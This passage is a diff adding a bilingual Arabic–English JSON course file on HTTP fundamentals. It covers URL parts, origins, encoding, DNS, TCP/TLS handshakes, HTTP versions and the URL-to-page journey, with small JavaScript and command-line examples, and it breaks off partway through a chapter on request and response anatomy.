@@ -1,0 +1,3035 @@
+{
+  "trackId": "http",
+  "intro": {
+    "ar": "HTTP هو اللغة اللي الـ browser والسيرفر والـ APIs بيتكلموا بيها، وأي web developer بيتسأل فيه مهما كان الـ framework. الكورس ده بيمشي معاك من الـ URL والـ DNS والـ handshakes، لـ HTTP بالتفصيل وتصميم الـ APIs، وبعدين أمان الـ browser (CORS و cookies و CSRF و XSS)، والـ authentication (JWT و OAuth)، وأخيراً الـ caching والأداء.",
+    "en": "HTTP is the language browsers, servers and APIs speak, and every web developer is asked about it regardless of framework. This course goes from URLs, DNS and handshakes to HTTP in depth and API design, then browser security (CORS, cookies, CSRF, XSS), authentication (JWT, OAuth) and finally caching and performance."
+  },
+  "parts": [
+    {
+      "id": "web",
+      "title": {
+        "ar": "الويب بيشتغل إزاي",
+        "en": "How the web works"
+      }
+    },
+    {
+      "id": "http",
+      "title": {
+        "ar": "HTTP بالتفصيل",
+        "en": "HTTP in depth"
+      }
+    },
+    {
+      "id": "api",
+      "title": {
+        "ar": "تصميم الـ APIs",
+        "en": "API design"
+      }
+    },
+    {
+      "id": "security",
+      "title": {
+        "ar": "الأمان في الـ browser",
+        "en": "Browser security"
+      }
+    },
+    {
+      "id": "auth",
+      "title": {
+        "ar": "الـ Authentication",
+        "en": "Authentication"
+      }
+    },
+    {
+      "id": "perf",
+      "title": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching and performance"
+      }
+    }
+  ],
+  "chapters": [
+    {
+      "id": "http-c01",
+      "part": "web",
+      "level": "basics",
+      "title": {
+        "ar": "تشريح الـ URL",
+        "en": "Anatomy of a URL"
+      },
+      "intro": {
+        "ar": "كل request بيبدأ بـ URL. لو فهمت أجزاءه هتفهم الـ origin والـ CORS والـ cookies والـ caching بعدين.",
+        "en": "Every request starts with a URL. Understanding its parts makes origins, CORS, cookies and caching much easier later."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "أجزاء الـ URL",
+            "en": "The parts of a URL"
+          },
+          "body": {
+            "ar": [
+              "خد مثال `https://user:pw@shop.example.com:8443/products/42?color=red&page=2#reviews`:",
+              "- `scheme` (أو protocol): `https` — بيحدد إزاي هنتكلم مع السيرفر.",
+              "- `host`: `shop.example.com` — اسم السيرفر اللي هيتحول لـ IP عن طريق الـ DNS.",
+              "- `port`: `8443` — لو مش مكتوب يبقى الافتراضي (`443` لـ https و `80` لـ http).",
+              "- `path`: `/products/42` — الـ resource اللي عايزه.",
+              "- `query`: `?color=red&page=2` — parameters إضافية على شكل key=value.",
+              "- `fragment`: `#reviews` — ده للـ browser بس، **مبيتبعتش للسيرفر خالص**.",
+              "الـ `user:pw@` دي userinfo قديمة ومش مستحبة؛ الـ browsers بتحذّر منها لأنها بتتستخدم في الـ phishing."
+            ],
+            "en": [
+              "Take `https://user:pw@shop.example.com:8443/products/42?color=red&page=2#reviews`:",
+              "- `scheme` (protocol): `https` — how we talk to the server.",
+              "- `host`: `shop.example.com` — the server name, resolved to an IP via DNS.",
+              "- `port`: `8443` — if omitted, the default is used (`443` for https, `80` for http).",
+              "- `path`: `/products/42` — the resource you want.",
+              "- `query`: `?color=red&page=2` — extra key=value parameters.",
+              "- `fragment`: `#reviews` — browser-only, **never sent to the server**.",
+              "The `user:pw@` userinfo part is legacy and discouraged; browsers warn about it because it is used in phishing."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const url = new URL('https://shop.example.com:8443/products/42?color=red&page=2#reviews');\nconsole.log(url.protocol); // https:\nconsole.log(url.hostname); // shop.example.com\nconsole.log(url.port);     // 8443\nconsole.log(url.pathname); // /products/42\nconsole.log(url.search);   // ?color=red&page=2\nconsole.log(url.hash);     // #reviews\nconsole.log(url.origin);   // https://shop.example.com:8443\n\n// The default port is hidden\nconsole.log(new URL('https://example.com:443/').port); // (empty string)",
+            "try": {
+              "ar": "غيّر الـ port لـ 443 وشوف الـ origin بقى إيه.",
+              "en": "Change the port to 443 and see what the origin becomes."
+            }
+          },
+          "tip": {
+            "ar": "الـ fragment مبيوصلش للسيرفر، فلو حد قالك \"اعمل routing على السيرفر بالـ #\" قوله مينفعش.",
+            "en": "The fragment never reaches the server, so server-side routing on `#` is impossible."
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ origin: scheme + host + port",
+            "en": "Origin: scheme + host + port"
+          },
+          "body": {
+            "ar": [
+              "الـ **origin** هو التلاتة مع بعض: scheme و host و port. لو أي واحد فيهم اختلف يبقى origin تاني.",
+              "ده أهم مفهوم في أمان الـ browser: الـ Same-Origin Policy والـ CORS بيتحكموا بالـ origin، مش بالـ domain بس.",
+              "- `https://app.example.com` و `http://app.example.com` → origins مختلفة (scheme).",
+              "- `https://app.example.com` و `https://api.example.com` → مختلفة (host)، بس **same-site** لأن الـ registrable domain واحد (`example.com`)."
+            ],
+            "en": [
+              "The **origin** is the triple scheme + host + port. If any of them differs, it is a different origin.",
+              "This is the core concept of browser security: the Same-Origin Policy and CORS work on origins, not just domains.",
+              "- `https://app.example.com` vs `http://app.example.com` → different origins (scheme).",
+              "- `https://app.example.com` vs `https://api.example.com` → different origins (host) but **same-site**, because the registrable domain (`example.com`) is the same."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "function sameOrigin(a, b) {\n  return new URL(a).origin === new URL(b).origin;\n}\nconsole.log(sameOrigin('https://app.example.com/a', 'https://app.example.com/b?x=1')); // true\nconsole.log(sameOrigin('https://app.example.com', 'http://app.example.com'));          // false\nconsole.log(sameOrigin('https://app.example.com', 'https://api.example.com'));         // false\nconsole.log(sameOrigin('https://app.example.com', 'https://app.example.com:443'));     // true\nconsole.log(sameOrigin('https://app.example.com', 'https://app.example.com:8443'));    // false",
+            "try": {
+              "ar": "جرّب localhost:3000 مقابل localhost:5173 — ده بالظبط سبب مشكلة الـ CORS في الـ dev.",
+              "en": "Try localhost:3000 vs localhost:5173 — exactly why you hit CORS in development."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ query string والـ encoding",
+            "en": "Query strings and encoding"
+          },
+          "body": {
+            "ar": [
+              "الـ URL مسموح فيه حروف معينة بس. أي حاجة تانية (مسافات، `&`، `=`، عربي) لازم تتعمل **percent-encoding**: `%20` للمسافة مثلاً.",
+              "أسهل وأأمن طريقة: متبنيش الـ query بإيدك بالـ string concatenation. استخدم `URLSearchParams` أو `encodeURIComponent` لكل قيمة.",
+              "- `URLSearchParams` بيكتب المسافة `+` (form encoding)، و `encodeURIComponent` بيكتبها `%20`. الاتنين السيرفر بيفهمهم في الـ query.",
+              "- خلي بالك من **double encoding**: لو عملت encode لقيمة متعملها encode قبل كده، `%20` هتبقى `%2520`."
+            ],
+            "en": [
+              "A URL only allows certain characters. Anything else (spaces, `&`, `=`, Arabic) must be **percent-encoded**, e.g. `%20` for a space.",
+              "The easiest and safest approach: never build query strings by concatenation. Use `URLSearchParams` or `encodeURIComponent` on every value.",
+              "- `URLSearchParams` writes a space as `+` (form encoding); `encodeURIComponent` writes `%20`. Servers accept both in a query.",
+              "- Beware of **double encoding**: encoding an already-encoded value turns `%20` into `%2520`."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "const q = 'shoes & bags';\n// Wrong: the & splits the value into a new parameter\nconst bad = new URL('https://shop.example.com/search?q=' + q + '&page=1');\nconsole.log(JSON.stringify(bad.searchParams.get('q'))); // \"shoes \"  (cut at the &)\n\n// Right: let URLSearchParams encode\nconst good = new URL('https://shop.example.com/search');\ngood.searchParams.set('q', q);\ngood.searchParams.set('page', '1');\nconsole.log(good.href); // https://shop.example.com/search?q=shoes+%26+bags&page=1\nconsole.log(good.searchParams.get('q')); // shoes & bags\n\nconsole.log(encodeURIComponent('مرحبا')); // %D9%85%D8%B1%D8%AD%D8%A8%D8%A7\nconsole.log(encodeURIComponent(encodeURIComponent('a b'))); // a%2520b  (double encoded!)",
+            "try": {
+              "ar": "جرّب searchParams.append مرتين بنفس الـ key، وبعدين getAll.",
+              "en": "Call searchParams.append twice with the same key, then use getAll."
+            }
+          },
+          "tip": {
+            "ar": "في الـ interview لو اتسألت عن bug في search: أول حاجة شك فيها هي الـ encoding.",
+            "en": "If an interview bug involves search or filters, suspect encoding first."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ URL = scheme + host + port + path + query + fragment",
+          "الـ fragment (#) مبيتبعتش للسيرفر",
+          "الـ origin = scheme + host + port",
+          "استخدم URLSearchParams / encodeURIComponent ومتعملش double encoding"
+        ],
+        "en": [
+          "URL = scheme + host + port + path + query + fragment",
+          "The fragment (#) is never sent to the server",
+          "Origin = scheme + host + port",
+          "Use URLSearchParams / encodeURIComponent and avoid double encoding"
+        ]
+      },
+      "related": []
+    },
+    {
+      "id": "http-c02",
+      "part": "web",
+      "level": "basics",
+      "title": {
+        "ar": "الـ DNS: من اسم لـ IP",
+        "en": "DNS: from name to IP"
+      },
+      "intro": {
+        "ar": "قبل أي request الـ browser محتاج يعرف الـ IP بتاع السيرفر. الـ DNS هو دليل التليفونات بتاع الإنترنت، وكتير من مشاكل الـ deploy أصلها DNS.",
+        "en": "Before any request the browser needs the server IP. DNS is the internet phone book, and many deploy problems are really DNS problems."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "رحلة الـ DNS lookup",
+            "en": "The DNS lookup journey"
+          },
+          "body": {
+            "ar": [
+              "لما تكتب `shop.example.com`:",
+              "- الـ browser يدوّر في الـ cache بتاعه، وبعدين الـ OS cache (وملف `hosts`).",
+              "- لو مش موجود، يسأل الـ **recursive resolver** (بتاع الـ ISP أو `1.1.1.1` / `8.8.8.8`).",
+              "- الـ resolver يسأل **root server** → يقوله اسأل سيرفرات `.com` (TLD) → يسأل الـ TLD → يقوله اسأل الـ **authoritative nameserver** بتاع `example.com` → ده اللي عنده الإجابة.",
+              "- كل إجابة بتتخزن في الـ cache لمدة الـ **TTL** بتاعها، عشان المرة الجاية تبقى سريعة جداً."
+            ],
+            "en": [
+              "When you type `shop.example.com`:",
+              "- The browser checks its own cache, then the OS cache (and the `hosts` file).",
+              "- On a miss, it asks a **recursive resolver** (your ISP, or `1.1.1.1` / `8.8.8.8`).",
+              "- The resolver asks a **root server** → \"ask the `.com` TLD servers\" → the TLD says \"ask the **authoritative nameserver** for `example.com`\" → that one has the answer.",
+              "- Every answer is cached for its **TTL**, so the next lookup is very fast."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: a resolver with a TTL cache\nconst authoritative = { 'shop.example.com': { ip: '203.0.113.10', ttl: 300 } };\nconst cache = new Map();\nfunction resolve(name, now) {\n  const hit = cache.get(name);\n  if (hit && hit.expires > now) return hit.ip + ' (cache)';\n  const rec = authoritative[name];            // root -> TLD -> authoritative\n  cache.set(name, { ip: rec.ip, expires: now + rec.ttl * 1000 });\n  return rec.ip + ' (full lookup)';\n}\nconsole.log(resolve('shop.example.com', 0));       // 203.0.113.10 (full lookup)\nconsole.log(resolve('shop.example.com', 60000));   // 203.0.113.10 (cache)\nconsole.log(resolve('shop.example.com', 301000));  // 203.0.113.10 (full lookup)",
+            "try": {
+              "ar": "غيّر الـ ttl لـ 60 وشوف إمتى الـ cache بيخلص.",
+              "en": "Change ttl to 60 and see when the cache expires."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "أنواع الـ records المهمة",
+            "en": "The records you should know"
+          },
+          "body": {
+            "ar": [
+              "- `A`: اسم → IPv4. `AAAA`: اسم → IPv6.",
+              "- `CNAME`: اسم → اسم تاني (alias)، زي `www` → `shop.example.com` أو → `myapp.vercel.app`. مينفعش على الـ apex (`example.com` نفسه) في الـ DNS التقليدي؛ الـ providers بيحلوها بـ ALIAS/ANAME أو CNAME flattening.",
+              "- `MX`: سيرفر الإيميل. `TXT`: نصوص للتحقق (SPF, DKIM، verification بتاع Google وغيره).",
+              "- `NS`: مين الـ nameservers المسؤولة عن الـ domain."
+            ],
+            "en": [
+              "- `A`: name → IPv4. `AAAA`: name → IPv6.",
+              "- `CNAME`: name → another name (alias), e.g. `www` → `shop.example.com` or → `myapp.vercel.app`. Not allowed at the apex (`example.com` itself) in classic DNS; providers solve it with ALIAS/ANAME or CNAME flattening.",
+              "- `MX`: mail servers. `TXT`: verification text (SPF, DKIM, Google site verification...).",
+              "- `NS`: which nameservers are authoritative for the domain."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "$ dig +short shop.example.com A\n203.0.113.10\n\n$ dig www.example.com CNAME +noall +answer\nwww.example.com.   300   IN   CNAME   shop.example.com.\n\n$ nslookup -type=MX example.com\nexample.com   mail exchanger = 10 mx1.mailhost.net.",
+            "try": {
+              "ar": "شغّل dig على الـ domain بتاعك وبص على الـ TTL.",
+              "en": "Run dig on your own domain and look at the TTL."
+            }
+          },
+          "tip": {
+            "ar": "قبل ما تنقل موقع لسيرفر جديد، قلّل الـ TTL بيوم قبلها عشان الـ switch يحصل بسرعة.",
+            "en": "Before migrating to a new server, lower the TTL a day earlier so the switch propagates quickly."
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ DNS والأداء",
+            "en": "DNS and performance"
+          },
+          "body": {
+            "ar": [
+              "الـ DNS lookup ممكن ياخد من ميلي ثانية لـ 100ms+. عشان كده:",
+              "- استخدم `<link rel=\"dns-prefetch\">` أو أحسن `<link rel=\"preconnect\">` للـ domains اللي هتحتاجها (CDN، API).",
+              "- قلّل عدد الـ domains المختلفة في الصفحة.",
+              "- الـ CDNs والـ load balancers بيستخدموا الـ DNS عشان يوجّهوا اليوزر لأقرب سيرفر (GeoDNS / anycast)."
+            ],
+            "en": [
+              "A DNS lookup can take from a millisecond to 100ms+. So:",
+              "- Use `<link rel=\"dns-prefetch\">` or better `<link rel=\"preconnect\">` for domains you will need (CDN, API).",
+              "- Reduce the number of distinct domains on a page.",
+              "- CDNs and load balancers use DNS to route users to the nearest server (GeoDNS / anycast)."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "<!-- Resolve DNS + open TCP/TLS early for the API and CDN -->\n<link rel=\"preconnect\" href=\"https://api.example.com\" crossorigin>\n<link rel=\"dns-prefetch\" href=\"https://cdn.example.com\">"
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "الـ DNS بيحوّل الاسم لـ IP",
+          "الترتيب: browser → OS → resolver → root → TLD → authoritative",
+          "كل إجابة بتتعمل cache لمدة الـ TTL",
+          "A/AAAA/CNAME/MX/TXT/NS أهم records",
+          "preconnect بيوفر وقت الـ DNS والـ handshake"
+        ],
+        "en": [
+          "DNS turns a name into an IP",
+          "Order: browser → OS → resolver → root → TLD → authoritative",
+          "Each answer is cached for its TTL",
+          "A/AAAA/CNAME/MX/TXT/NS are the key records",
+          "preconnect saves DNS + handshake time"
+        ]
+      },
+      "related": [
+        "http-l01"
+      ]
+    },
+    {
+      "id": "http-c03",
+      "part": "web",
+      "level": "basics",
+      "title": {
+        "ar": "TCP و TLS وإصدارات HTTP",
+        "en": "TCP, TLS and HTTP versions"
+      },
+      "intro": {
+        "ar": "بعد الـ IP لازم يتفتح connection آمن قبل ما أول byte من HTTP يتبعت. فهم الـ handshakes بيشرح ليه HTTP/2 و HTTP/3 أسرع.",
+        "en": "After the IP, a secure connection must be opened before the first HTTP byte. Understanding handshakes explains why HTTP/2 and HTTP/3 are faster."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "الـ TCP three-way handshake",
+            "en": "The TCP three-way handshake"
+          },
+          "body": {
+            "ar": [
+              "TCP بيدي connection موثوق: البيانات بتوصل كاملة وبالترتيب، ولو packet ضاعت بتتبعت تاني.",
+              "الفتح بياخد **round trip كامل (1 RTT)**: الـ client يبعت `SYN`، السيرفر يرد `SYN-ACK`، الـ client يبعت `ACK`. بعدها بس تقدر تبعت data.",
+              "عشان كده إعادة استخدام الـ connection (`keep-alive`) مهمة جداً: كل connection جديد = RTT زيادة."
+            ],
+            "en": [
+              "TCP gives a reliable connection: data arrives complete and in order, and lost packets are retransmitted.",
+              "Opening it costs **one full round trip (1 RTT)**: client sends `SYN`, server replies `SYN-ACK`, client sends `ACK`. Only then can data flow.",
+              "That is why connection reuse (`keep-alive`) matters: every new connection is an extra RTT."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "Client                                Server\n  | ---- SYN (seq=x) ------------------> |\n  | <--- SYN-ACK (seq=y, ack=x+1) ------ |   1 RTT\n  | ---- ACK (ack=y+1) ----------------> |\n  | ==== TLS handshake (1 RTT in 1.3) == |\n  | ---- GET / HTTP/1.1 ---------------> |\n  | <--- HTTP/1.1 200 OK --------------- |"
+          }
+        },
+        {
+          "heading": {
+            "ar": "الـ TLS handshake",
+            "en": "The TLS handshake"
+          },
+          "body": {
+            "ar": [
+              "الـ TLS هو اللي بيحوّل HTTP لـ HTTPS. بيعمل 3 حاجات: **تشفير** (محدش يقرا)، **integrity** (محدش يعدّل)، و**authentication** (السيرفر بيثبت إنه هو عن طريق certificate موقّع من CA).",
+              "- في TLS 1.3: الـ client يبعت `ClientHello` فيه key share، السيرفر يرد بـ `ServerHello` + الـ certificate + `Finished`. **1 RTT** بس (TLS 1.2 كان 2 RTT).",
+              "- الـ key exchange بيستخدم (EC)DHE، فبيدي **forward secrecy**: لو الـ private key اتسرق بعدين، الـ traffic القديم ميتفكّش.",
+              "- الـ **SNI** في الـ ClientHello بيقول للسيرفر انت عايز أنهي domain، عشان سيرفر واحد يخدم كذا certificate."
+            ],
+            "en": [
+              "TLS turns HTTP into HTTPS. It provides **encryption** (nobody can read), **integrity** (nobody can modify) and **authentication** (the server proves its identity with a CA-signed certificate).",
+              "- In TLS 1.3 the client sends `ClientHello` with a key share; the server answers with `ServerHello` + certificate + `Finished`. Only **1 RTT** (TLS 1.2 needed 2).",
+              "- Key exchange uses (EC)DHE, giving **forward secrecy**: if the private key leaks later, old traffic still cannot be decrypted.",
+              "- **SNI** in the ClientHello tells the server which domain you want, so one server can host many certificates."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: time to first byte for a new HTTPS connection\nfunction firstByteMs({ rtt, dns = 0, tls = '1.3', http = 'h2' }) {\n  const tcp = http === 'h3' ? 0 : rtt;           // QUIC has no separate TCP handshake\n  const tlsCost = http === 'h3' ? rtt : (tls === '1.2' ? 2 * rtt : rtt);\n  const request = rtt;                           // send request, wait for first byte\n  return dns + tcp + tlsCost + request;\n}\nconsole.log(firstByteMs({ rtt: 50, dns: 20, tls: '1.2', http: 'h1' })); // 220\nconsole.log(firstByteMs({ rtt: 50, dns: 20, tls: '1.3', http: 'h2' })); // 170\nconsole.log(firstByteMs({ rtt: 50, dns: 20, http: 'h3' }));             // 120",
+            "try": {
+              "ar": "جرّب rtt = 200 (يوزر على 3G بعيد) وشوف الفرق بيكبر قد إيه.",
+              "en": "Try rtt = 200 (a far-away 3G user) and see how the gap grows."
+            }
+          },
+          "tip": {
+            "ar": "في الـ interview: \"HTTPS بيحمي الـ path والـ headers والـ body، بس الـ IP واسم الـ domain (SNI) لسه باينين\".",
+            "en": "Interview line: \"HTTPS protects the path, headers and body, but the IP and the domain name (SNI) are still visible\"."
+          }
+        },
+        {
+          "heading": {
+            "ar": "HTTP/1.1 → HTTP/2",
+            "en": "HTTP/1.1 → HTTP/2"
+          },
+          "body": {
+            "ar": [
+              "**HTTP/1.1**: نصّي، و request واحد في نفس الوقت على كل connection. الـ browser بيفتح ~6 connections لكل origin، وأي response بطيء بيعطّل اللي وراه (**head-of-line blocking**). عشان كده كنا بنعمل hacks زي bundling و sprites و domain sharding.",
+              "**HTTP/2**: binary، وبيعمل **multiplexing**: requests كتير بالتوازي على connection واحد كـ streams. كمان فيه **HPACK** لضغط الـ headers، و priorities.",
+              "بس الـ HTTP/2 لسه فوق TCP: لو packet واحدة ضاعت، TCP بيوقف **كل** الـ streams لحد ما تتبعت تاني (head-of-line blocking على مستوى TCP)."
+            ],
+            "en": [
+              "**HTTP/1.1**: text-based, one in-flight request per connection. Browsers open ~6 connections per origin, and one slow response blocks those behind it (**head-of-line blocking**). Hence old hacks like bundling, sprites and domain sharding.",
+              "**HTTP/2**: binary, with **multiplexing**: many requests in parallel on one connection as streams. Also **HPACK** header compression and priorities.",
+              "But HTTP/2 still runs on TCP: if one packet is lost, TCP stalls **all** streams until it is retransmitted (head-of-line blocking at the TCP level)."
+            ]
+          }
+        },
+        {
+          "heading": {
+            "ar": "HTTP/3 و QUIC",
+            "en": "HTTP/3 and QUIC"
+          },
+          "body": {
+            "ar": [
+              "**HTTP/3** شغال فوق **QUIC**، و QUIC شغال فوق **UDP**. الـ QUIC بيعمل الـ reliability بنفسه لكل stream لوحده، فضياع packet بيأثر على الـ stream بتاعها بس.",
+              "- الـ transport والـ TLS 1.3 handshake في **1 RTT** واحد، ولو اتصلت قبل كده ممكن **0-RTT**.",
+              "- **Connection migration**: الـ connection متربط بـ connection ID مش بالـ IP، فلما تتنقل من Wi‑Fi لـ 4G مبيتقطعش.",
+              "- السيرفر بيعلن إنه بيدعم HTTP/3 بـ header زي `Alt-Svc: h3=\":443\"`."
+            ],
+            "en": [
+              "**HTTP/3** runs on **QUIC**, which runs on **UDP**. QUIC handles reliability per stream, so a lost packet only stalls its own stream.",
+              "- Transport + TLS 1.3 handshake in **1 RTT**, and **0-RTT** on resumption.",
+              "- **Connection migration**: the connection is tied to a connection ID, not the IP, so switching from Wi‑Fi to 4G does not drop it.",
+              "- Servers advertise HTTP/3 with a header such as `Alt-Svc: h3=\":443\"`."
+            ]
+          },
+          "example": {
+            "lang": "bash",
+            "runnable": false,
+            "code": "$ curl -sI --http2 https://example.com | head -1\nHTTP/2 200\n\n$ curl -sI https://example.com | grep -i alt-svc\nalt-svc: h3=\":443\"; ma=86400"
+          },
+          "tip": {
+            "ar": "الـ 0-RTT data ممكن تتعمل لها replay، فالسيرفرات بتقبل فيها requests آمنة (GET) بس.",
+            "en": "0-RTT data can be replayed, so servers only accept safe requests (GET) in it."
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "TCP handshake = 1 RTT قبل أي data",
+          "TLS 1.3 = 1 RTT وبيدي encryption + integrity + authentication",
+          "HTTP/2 = multiplexing على connection واحد بس عنده TCP head-of-line blocking",
+          "HTTP/3 = QUIC فوق UDP: handshake أسرع و connection migration"
+        ],
+        "en": [
+          "TCP handshake = 1 RTT before any data",
+          "TLS 1.3 = 1 RTT, providing encryption + integrity + authentication",
+          "HTTP/2 = multiplexing on one connection, but TCP head-of-line blocking remains",
+          "HTTP/3 = QUIC over UDP: faster handshake and connection migration"
+        ]
+      },
+      "related": [
+        "http-l03",
+        "http-l02"
+      ]
+    },
+    {
+      "id": "http-c04",
+      "part": "web",
+      "level": "basics",
+      "title": {
+        "ar": "إيه اللي بيحصل لما تكتب URL وتدوس Enter؟",
+        "en": "What happens when you type a URL and press Enter?"
+      },
+      "intro": {
+        "ar": "ده من أشهر أسئلة الـ interviews لأنه بيربط كل حاجة: DNS و TCP و TLS و HTTP والـ rendering. الإجابة الحلوة بتمشي بالترتيب وبتقف عند النقط المهمة.",
+        "en": "One of the most famous interview questions because it ties everything together: DNS, TCP, TLS, HTTP and rendering. A good answer walks through it in order and pauses on the key points."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "من الكيبورد للـ response",
+            "en": "From the keyboard to the response"
+          },
+          "body": {
+            "ar": [
+              "- **Parse**: الـ browser يقرر هل ده URL ولا كلمة بحث. لو مفيش scheme يجرّب `https://` (وموجود HSTS preload list بتجبره).",
+              "- **Cache check**: لو فيه service worker أو response متخزن fresh في الـ HTTP cache، ممكن يرجع من غير network خالص.",
+              "- **DNS** → IP.",
+              "- **TCP + TLS** (أو QUIC لـ HTTP/3) → connection آمن.",
+              "- **HTTP request**: `GET /` مع headers زي `Host` و `Accept` و `Cookie`.",
+              "- السيرفر (غالباً وراه CDN و load balancer) يرد بـ status و headers و HTML. ممكن يكون `301` redirect فالرحلة تتكرر."
+            ],
+            "en": [
+              "- **Parse**: the browser decides whether it is a URL or a search term. Without a scheme it tries `https://` (the HSTS preload list can force it).",
+              "- **Cache check**: a service worker or a fresh response in the HTTP cache may answer without any network.",
+              "- **DNS** → IP.",
+              "- **TCP + TLS** (or QUIC for HTTP/3) → a secure connection.",
+              "- **HTTP request**: `GET /` with headers such as `Host`, `Accept`, `Cookie`.",
+              "- The server (usually behind a CDN and load balancer) replies with a status, headers and HTML. A `301` redirect restarts the trip."
+            ]
+          },
+          "example": {
+            "lang": "js",
+            "runnable": true,
+            "code": "// Simulation: the steps and their cost for a first visit\nconst steps = [\n  ['DNS lookup', 30],\n  ['TCP handshake', 40],\n  ['TLS 1.3 handshake', 40],\n  ['Request + server time + first byte', 120],\n  ['Download HTML', 30],\n];\nlet t = 0;\nfor (const [name, ms] of steps) {\n  t += ms;\n  console.log(name.padEnd(36) + 't=' + t + 'ms');\n}\n// DNS lookup                          t=30ms\n// ...\n// Download HTML                       t=260ms",
+            "try": {
+              "ar": "شيل خطوة الـ DNS و TCP و TLS (connection متفتح قبل كده) وشوف التوفير.",
+              "en": "Remove the DNS, TCP and TLS steps (a reused connection) and see the savings."
+            }
+          }
+        },
+        {
+          "heading": {
+            "ar": "من الـ HTML للـ pixels",
+            "en": "From HTML to pixels"
+          },
+          "body": {
+            "ar": [
+              "- الـ browser يعمل parse للـ HTML ويبني الـ **DOM**، ويلاقي `<link rel=stylesheet>` و `<script>` فيبدأ يجيبهم.",
+              "- الـ CSS يتبني منه **CSSOM**. الـ CSS **render-blocking**: الصفحة مش هتترسم قبله.",
+              "- الـ `<script>` العادي **parser-blocking**؛ عشان كده بنستخدم `defer` أو `type=\"module\"`.",
+              "- DOM + CSSOM → **render tree** → **layout** (المقاسات والأماكن) → **paint** → **composite** على الـ GPU.",
+              "بعدها الـ JavaScript بيشتغل ويعمل hydration لو SPA/SSR، ويبدأ يجيب API calls."
+            ],
+            "en": [
+              "- The browser parses HTML into the **DOM**, discovering `<link rel=stylesheet>` and `<script>` tags and fetching them.",
+              "- CSS is parsed into the **CSSOM**. CSS is **render-blocking**: nothing is painted before it.",
+              "- A classic `<script>` is **parser-blocking**; that is why we use `defer` or `type=\"module\"`.",
+              "- DOM + CSSOM → **render tree** → **layout** (sizes and positions) → **paint** → **composite** on the GPU.",
+              "Then JavaScript runs, hydrates if it is an SPA/SSR app, and starts API calls."
+            ]
+          },
+          "tip": {
+            "ar": "ابدأ الإجابة بـ \"هقسمها لـ network و rendering\"، وبعدين اسأل الـ interviewer يحب تتعمق في أنهي جزء.",
+            "en": "Start with \"I will split it into networking and rendering\", then ask which part the interviewer wants you to go deeper on."
+          }
+        },
+        {
+          "heading": {
+            "ar": "نقط تميّز إجابتك",
+            "en": "Points that make your answer stand out"
+          },
+          "body": {
+            "ar": [
+              "- **HSTS**: لو الموقع بعت `Strict-Transport-Security` قبل كده، الـ browser بيحوّل لـ https داخلياً من غير ما يروح للسيرفر بـ http.",
+              "- **Connection reuse** و HTTP/2 multiplexing: الـ requests اللي بعد كده لنفس الـ origin مش بتدفع handshake تاني.",
+              "- **CDN**: الـ static files بتيجي من edge قريب، وممكن الـ HTML كمان.",
+              "- **Preload scanner**: الـ browser بيبص قدام في الـ HTML ويبدأ يحمّل الـ resources حتى لو الـ parser واقف عند script."
+            ],
+            "en": [
+              "- **HSTS**: if the site sent `Strict-Transport-Security` before, the browser upgrades to https internally without ever hitting http.",
+              "- **Connection reuse** and HTTP/2 multiplexing: later requests to the same origin skip the handshakes.",
+              "- **CDN**: static files come from a nearby edge, sometimes the HTML too.",
+              "- **Preload scanner**: the browser looks ahead in the HTML and starts fetching resources even while the parser is blocked on a script."
+            ]
+          }
+        }
+      ],
+      "summary": {
+        "ar": [
+          "Parse → cache → DNS → TCP/TLS → HTTP → response",
+          "HTML → DOM، CSS → CSSOM، وبعدين layout و paint و composite",
+          "الـ CSS render-blocking والـ script العادي parser-blocking",
+          "اذكر HSTS و connection reuse و CDN عشان تتميز"
+        ],
+        "en": [
+          "Parse → cache → DNS → TCP/TLS → HTTP → response",
+          "HTML → DOM, CSS → CSSOM, then layout, paint and composite",
+          "CSS is render-blocking; a classic script is parser-blocking",
+          "Mention HSTS, connection reuse and CDNs to stand out"
+        ]
+      },
+      "related": [
+        "http-l01",
+        "http-l29"
+      ]
+    },
+    {
+      "id": "http-c05",
+      "part": "http",
+      "level": "basics",
+      "title": {
+        "ar": "تشريح الـ request والـ response",
+        "en": "Anatomy of a request and a response"
+      },
+      "intro": {
+        "ar": "HTTP في الآخر رسايل نصّية (في HTTP/1.1) ليها شكل ثابت. لو شفت الرسالة الخام هتفهم أي framework بيعمل إيه من ورا.",
+        "en": "HTTP is ultimately text messages (in HTTP/1.1) with a fixed shape. Once you see the raw message you understand what every framework does behind the scenes."
+      },
+      "sections": [
+        {
+          "heading": {
+            "ar": "شكل الرسالة الخام",
+            "en": "The raw message"
+          },
+          "body": {
+            "ar": [
+              "الـ **request**: سطر أول فيه `METHOD path VERSION`، وبعده headers كل واحد `Name: value`، وبعدين **سطر فاضي**، وبعدين الـ body (اختياري).",
+              "الـ **response**: سطر أول فيه `VERSION status reason`، وبعده headers، سطر فاضي، والـ body.",
+              "السطور بتنتهي بـ `\\r\\n` (CRLF). الـ `Content-Length` بيقول الـ body طوله كام byte، أو `Transfer-Encoding: chunked` لو الطول مش معروف مسبقاً."
+            ],
+            "en": [
+              "A **request**: a start line `METHOD path VERSION`, then headers as `Name: value`, then an **empty line**, then an optional body.",
+              "A **response**: a status line `VERSION status reason`, headers, an empty line, and the body.",
